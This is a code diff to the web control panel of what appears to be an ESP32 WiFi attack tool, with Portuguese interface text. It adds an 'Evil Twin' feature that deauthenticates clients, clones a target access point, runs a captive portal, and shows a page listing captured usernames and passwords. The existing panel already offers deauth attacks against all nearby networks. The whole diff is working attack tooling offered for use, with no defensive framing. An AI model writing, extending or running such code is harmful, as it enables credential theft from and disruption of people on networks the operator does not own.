@@ -2,12 +2,16 @@
 #include "web_interface.h"
 #include "definitions.h"
 #include "deauth.h"
+#include "evil_twin.h"
 
 WebServer server(80);
 int num_networks;
 
 // Move the function declaration to the top
 String getEncryptionType(wifi_auth_mode_t encryptionType);
+void handle_evil_twin();
+void handle_stop_evil_twin();
+void handle_credentials();
 
 void redirect_root() {
   server.sendHeader("Location", "/");
@@ -119,11 +123,21 @@ void handle_root() {
         <h2>Deauth all Networks</h2>
         <input type="text" name="reason" placeholder="Reason code">
         <input type="submit" value="Deauth All">
-    </form>
-
-    <form method="post" action="/stop">
+    </form>    <form method="post" action="/stop">
         <input type="submit" value="Stop Deauth-Attack">
     </form>
+
+    <form method="post" action="/evil_twin">
+        <h2>🎭 Evil Twin Attack</h2>
+        <input type="text" name="net_num" placeholder="Network Number for Evil Twin">
+        <input type="submit" value="🚀 Launch Evil Twin" style="background-color: #e74c3c;">
+    </form>
+
+    <form method="post" action="/stop_evil_twin">
+        <input type="submit" value="🛑 Stop Evil Twin" style="background-color: #95a5a6;">
+    </form>
+
+    <p>📊 Captured credentials: )" + String(captured_count) + R"(</p>
 
     <h2>Reason Codes</h2>
     <table>
@@ -306,12 +320,282 @@ void handle_stop() {
   redirect_root();
 }
 
+void handle_evil_twin() {
+  int wifi_number = server.arg("net_num").toInt();
+
+  String html = R"(
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🎭 Evil Twin Attack</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+        .alert {
+            background: white;
+            color: #333;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+            text-align: center;
+            max-width: 500px;
+        }
+        .alert.error {
+            border-left: 4px solid #e74c3c;
+        }
+        .alert.success {
+            border-left: 4px solid #27ae60;
+        }
+        .button {
+            display: inline-block;
+            padding: 12px 24px;
+            margin-top: 20px;
+            background: #667eea;
+            color: white;
+            text-decoration: none;
+            border-radius: 8px;
+            transition: background-color 0.3s;
+        }
+        .button:hover {
+            background: #5a67d8;
+        }
+        .network-info {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 8px;
+            margin: 20px 0;
+        }
+    </style>
+</head>
+<body>
+    <div class="alert)";
+
+  if (wifi_number < num_networks) {
+    String ssid = WiFi.SSID(wifi_number);
+    int channel = WiFi.channel(wifi_number);
+    
+    html += R"( success">
+        <h2>🎭 Iniciando Evil Twin Attack!</h2>
+        <div class="network-info">
+            <strong>🎯 Alvo:</strong> )" + ssid + R"(<br>
+            <strong>📡 Canal:</strong> )" + String(channel) + R"(<br>
+            <strong>📍 Status:</strong> Clonando rede...
+        </div>
+        <p>⚠️ <strong>Fases do ataque:</strong></p>
+        <p>1️⃣ Desconectando clientes da rede original</p>
+        <p>2️⃣ Criando AP falso idêntico</p>
+        <p>3️⃣ Ativando captive portal</p>
+        <p><strong>📲 Acesse as credenciais em:</strong> <a href="/credentials" target="_blank">Ver Capturas</a></p>
+    </div>)";
+    
+    start_evil_twin_attack(wifi_number);
+  } else {
+    html += R"( error">
+        <h2>❌ Erro: Número de Rede Inválido</h2>
+        <p>Por favor, selecione um número de rede válido da lista.</p>
+    </div>)";
+  }
+
+  html += R"(
+    <a href="/" class="button">🏠 Voltar ao Início</a>
+</body>
+</html>
+  )";
+
+  server.send(200, "text/html", html);
+}
+
+void handle_stop_evil_twin() {
+  stop_evil_twin();
+  
+  String html = R"(
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🛑 Evil Twin Parado</title>
+    <meta http-equiv="refresh" content="3;url=/">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            background: linear-gradient(135deg, #ff6b6b 0%, #ee5a24 100%);
+        }
+        .alert {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+            text-align: center;
+            border-left: 4px solid #95a5a6;
+        }
+    </style>
+</head>
+<body>
+    <div class="alert">
+        <h2>🛑 Evil Twin Attack Parado</h2>
+        <p>✅ Captive portal desativado</p>
+        <p>✅ AP falso desconectado</p>
+        <p>✅ Retornando ao modo normal</p>
+        <p><small>Redirecionando em 3 segundos...</small></p>
+    </div>
+</body>
+</html>
+  )";
+
+  server.send(200, "text/html", html);
+}
+
+void handle_credentials() {
+  String html = R"(
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>📊 Credenciais Capturadas</title>
+    <meta http-equiv="refresh" content="10">
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            margin: 20px;
+            background: #f4f4f4;
+        }
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+        }
+        h1 {
+            color: #333;
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .stats {
+            background: #667eea;
+            color: white;
+            padding: 20px;
+            border-radius: 8px;
+            margin-bottom: 30px;
+            text-align: center;
+        }
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-bottom: 20px;
+        }
+        th, td {
+            padding: 12px;
+            text-align: left;
+            border-bottom: 1px solid #ddd;
+        }
+        th {
+            background: #34495e;
+            color: white;
+        }
+        tr:nth-child(even) {
+            background: #f8f9fa;
+        }
+        .button {
+            display: inline-block;
+            padding: 12px 24px;
+            background: #667eea;
+            color: white;
+            text-decoration: none;
+            border-radius: 8px;
+            margin: 10px 5px;
+        }
+        .no-data {
+            text-align: center;
+            color: #666;
+            font-style: italic;
+            padding: 40px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>📊 Credenciais Capturadas - Evil Twin</h1>
+        
+        <div class="stats">
+            <h3>📈 Estatísticas</h3>
+            <p><strong>Total de Capturas:</strong> )" + String(captured_count) + R"(</p>
+            <p><strong>Status:</strong> )" + (evil_twin_mode == EVIL_TWIN_CAPTURING ? "🟢 Ativo" : "🔴 Inativo") + R"(</p>
+        </div>)";
+
+  if (captured_count > 0) {
+    html += R"(
+        <h3>🔐 Credenciais Interceptadas:</h3>
+        <table>
+            <tr>
+                <th>#</th>
+                <th>👤 Usuário</th>
+                <th>🔐 Senha</th>
+                <th>⏰ Timestamp</th>
+            </tr>)";
+
+    for (int i = 0; i < captured_count; i++) {
+      unsigned long timestamp = captured_creds[i].timestamp;
+      unsigned long seconds = timestamp / 1000;
+      unsigned long minutes = seconds / 60;
+      unsigned long hours = minutes / 60;
+      
+      html += "<tr>";
+      html += "<td>" + String(i + 1) + "</td>";
+      html += "<td><strong>" + String(captured_creds[i].username) + "</strong></td>";
+      html += "<td><code>" + String(captured_creds[i].password) + "</code></td>";
+      html += "<td>" + String(hours) + "h " + String(minutes % 60) + "m " + String(seconds % 60) + "s</td>";
+      html += "</tr>";
+    }
+
+    html += "</table>";
+  } else {
+    html += R"(
+        <div class="no-data">
+            <h3>📭 Nenhuma credencial capturada ainda</h3>
+            <p>As credenciais aparecerão aqui quando os usuários tentarem se conectar ao AP falso.</p>
+        </div>)";
+  }
+
+  html += R"(
+        <div style="text-align: center; margin-top: 30px;">
+            <a href="/" class="button">🏠 Voltar ao Início</a>
+            <a href="/credentials" class="button">🔄 Atualizar</a>
+        </div>
+    </div>
+</body>
+</html>
+  )";
+
+  server.send(200, "text/html", html);
+}
+
 void start_web_interface() {
   server.on("/", handle_root);
   server.on("/deauth", handle_deauth);
   server.on("/deauth_all", handle_deauth_all);
   server.on("/rescan", handle_rescan);
   server.on("/stop", handle_stop);
+  server.on("/evil_twin", handle_evil_twin);
+  server.on("/stop_evil_twin", handle_stop_evil_twin);
+  server.on("/credentials", handle_credentials);
 
   server.begin();
 }
